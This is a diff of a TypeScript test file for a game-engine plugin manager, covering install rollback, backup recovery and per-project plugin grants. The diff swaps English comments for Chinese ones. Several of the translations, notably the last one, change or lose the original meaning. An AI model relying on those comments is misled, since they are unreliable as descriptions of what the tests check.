       expect(services.index.versions("ohmygame/blender")).toHaveLength(1);
       expect(services.grants.plugin("ohmygame/blender")?.everyProject).toBe(false);
       await mkdir(path.join(dir, "empty"));
       await expect(services.installManaged(path.join(dir, "empty"))).rejects.toThrow("Not a valid plugin");
-      // A copy that can't take over leaves the one in use in place.
+      // 无法接手的副本留下了使用中的副本。
       const installed = path.join(services.packagesDirectory, "ohmygame", "blender", entry.version);
       const before = await readFile(path.join(installed, ".ohmygame-plugin", "plugin.json"), "utf8");
       const add = vi.spyOn(services.index, "add").mockResolvedValueOnce({ ok: false, issues: [{ path: "plugin.json", message: "unreadable" }] } as never);
@@ -1642,8 +1642,7 @@ describe("plugin releases", () => {
       await expect(readFile(path.join(installed, "added.txt"))).rejects.toThrow();
       expect((await readdir(services.packagesDirectory)).filter((name) => name.startsWith("."))).toEqual([]);
 
-      // If the installation directory disappears before rollback can restore it,
-      // the backup is still available for recovery.
+      // 如果安装目录在回滚可以恢复之前消失，备份仍然可供恢复。
       const interrupted = vi.spyOn(services.index, "add").mockImplementationOnce(async (target) => {
         await rm(path.dirname(target), { recursive: true });
         throw new Error("index write failed");
@@ -1690,15 +1689,15 @@ describe("plugin releases", () => {
       expect(results.map((result) => (result.ok ? [] : result.issues))).toEqual(results.map(() => []));
       expect(services.grants.plugin("ohmygame/godot")?.allowed).toEqual(expect.arrayContaining(["native"]));
       expect(services.index.entries().map((entry) => entry.id)).toEqual(expect.arrayContaining(["ohmygame/game-studio", "ohmygame/godot", "ohmygame/taptap-maker", "ohmygame/unreal-engine"]));
-      // One that only adds Skills asks for nothing, so it is simply on.
+      // 仅增加技能的一款不需要任何东西，所以它只是开着。
       expect(services.grants.plugin("ohmygame/game-studio")).toEqual({ enabled: true, allowed: [] });
-      // One that starts off is allowed too, and stays off until the person turns it on.
+      // 开始的也允许，并且保持关闭，直到人打开它。
       expect(services.grants.plugin("ohmygame/taptap-maker")).toMatchObject({ enabled: true, allowed: expect.arrayContaining(["native"]) });
       expect(services.onInEveryProject("ohmygame/taptap-maker")).toBe(false);
       await services.setEveryProject("ohmygame/unreal-engine", true);
       await services.addBundled(BUNDLED);
       expect(services.grants.plugin("ohmygame/unreal-engine")).toMatchObject({ enabled: true, everyProject: true });
-      // One the person turned off in every project stays off at the next start.
+      // 下一个开始时，每个项目中的人都会关闭一个。
       await services.setEveryProject("ohmygame/godot", false);
       await services.addBundled(BUNDLED);
       expect(services.onInEveryProject("ohmygame/godot")).toBe(false);
